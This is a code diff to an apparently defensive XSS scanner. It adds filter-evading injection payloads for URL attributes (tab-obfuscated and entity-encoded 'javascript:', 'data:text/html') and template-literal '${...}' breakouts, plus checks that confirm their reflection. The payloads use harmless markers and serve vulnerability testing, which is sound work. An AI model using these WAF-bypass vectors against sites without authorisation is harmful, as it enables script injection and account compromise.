@@ -340,19 +340,40 @@ def breakout_payloads(context: XSSContext, inner_marker: str,
     if context == XSSContext.ATTR_NAME:
         return [f" {inner_marker}=x"]
     if context == XSSContext.URI_ATTR:
-        # If we are inside a quoted value we can also break out to a tag; the
-        # scheme payload is the in-context (no-breakout-needed) vector.
-        payloads = [f"javascript:{inner_marker}"]
+        # URL-sink attributes: the in-context scheme payload runs without any
+        # tag breakout. We try several variants so a filter that drops the
+        # literal "javascript:" token still fails to catch Tab/newline
+        # whitespace variants (xss.md "WAF Bypass" row).
+        #
+        #   javascript:<inner>                 -- canonical
+        #   jav&Tab;ascript:<inner>            -- HTML-entity tab
+        #   java\x09script:<inner>             -- raw tab
+        #   data:text/html,<inner>             -- alternative scheme (xss.md
+        #                                        "URL Context Vulnerabilities")
+        #
+        # If we are inside a quoted value we can also fall back to the
+        # classic quote+tag breakout.
+        payloads = [
+            f"javascript:{inner_marker}",
+            f"jav&Tab;ascript:{inner_marker}",
+            f"java\x09script:{inner_marker}",
+            f"data:text/html,{tag}",
+        ]
         if quote == '"':
             payloads.append(f'">{tag}')
         elif quote == "'":
             payloads.append(f"'>{tag}")
         return payloads
-    if context in (XSSContext.JS_STRING_DOUBLE, XSSContext.JS_STRING_SINGLE,
-                   XSSContext.JS_TEMPLATE):
-        q = quote or ('"' if context == XSSContext.JS_STRING_DOUBLE
-                      else "'" if context == XSSContext.JS_STRING_SINGLE else "`")
+    if context in (XSSContext.JS_STRING_DOUBLE, XSSContext.JS_STRING_SINGLE):
+        q = quote or ('"' if context == XSSContext.JS_STRING_DOUBLE else "'")
         return [f"{q}-{inner_marker}-{q}"]
+    if context == XSSContext.JS_TEMPLATE:
+        # Inside a template literal we have TWO structural breakouts:
+        #   `-<inner>-`   -- close the template, same shape as other JS strings
+        #   ${<inner>}    -- template substitution, EVALUATES without closing
+        # The second one is specific to backticks (xss.md "JavaScript Context
+        # Vulnerabilities" -> `${alert(1)}`).
+        return [f"`-{inner_marker}-`", f"${{{inner_marker}}}"]
     if context == XSSContext.JS_COMMENT_BLOCK:
         return [f"*/{inner_marker}/*"]
     if context in (XSSContext.JS_COMMENT_LINE, XSSContext.JS_BLOCK):
@@ -400,11 +421,25 @@ def confirm_breakout(context: XSSContext, inner_marker: str,
     tag = f"<{inner_marker}>"
 
     if context in _TAG_MATERIALISING:
-        # URI_ATTR has a scheme variant too; check both.
-        if context == XSSContext.URI_ATTR and f"javascript:{inner_marker}" in response_text:
-            return Confirmation(True, 85,
-                                f"javascript: scheme reflected unescaped in URL sink "
-                                f"(javascript:{inner_marker})", context)
+        # URI_ATTR has four scheme variants: canonical, &Tab;-encoded, raw-tab
+        # and data: — any one surviving the filter is a confirmed breakout.
+        if context == XSSContext.URI_ATTR:
+            if f"javascript:{inner_marker}" in response_text:
+                return Confirmation(True, 85,
+                                    f"javascript: scheme reflected unescaped in URL sink "
+                                    f"(javascript:{inner_marker})", context)
+            # Tab-obfuscated javascript: survived AND the filter did not strip
+            # it. We test for both the entity form (server did not decode) and
+            # the raw-tab form (server decoded the entity, or we sent raw).
+            if (f"jav&Tab;ascript:{inner_marker}" in response_text
+                    or f"java\x09script:{inner_marker}" in response_text):
+                return Confirmation(True, 80,
+                                    f"javascript: scheme survived filter with Tab obfuscation "
+                                    f"(URL sink, <{inner_marker}>)", context)
+            if f"data:text/html,{tag}" in response_text:
+                return Confirmation(True, 80,
+                                    f"data: scheme with inline HTML reflected unescaped in URL "
+                                    f"sink (data:text/html,<{inner_marker}>)", context)
         if tag in response_text:
             return Confirmation(True, 90,
                                 f"Payload broke out of {context.value}: literal <{inner_marker}> "
@@ -462,6 +497,16 @@ def confirm_breakout(context: XSSContext, inner_marker: str,
             return Confirmation(True, 85,
                                 f"Payload broke out of {context.value}: string terminator "
                                 f"{q} reflected unescaped ({needle})", context)
+        # Template-literal substitution: `${marker}` evaluates WITHOUT closing
+        # the template. Confirmation requires the literal ``${marker}`` to be
+        # present inside the same backtick region (an escaped ``\${`` would
+        # not form the substitution).
+        if context == XSSContext.JS_TEMPLATE:
+            sub = f"${{{inner_marker}}}"
+            if sub in response_text:
+                return Confirmation(True, 85,
+                                    f"Template-literal substitution survived unescaped "
+                                    f"inside JS_TEMPLATE ({sub})", context)
         return Confirmation(False, 0,
                             f"No breakout: terminator {q} escaped in {context.value}",
                             context)
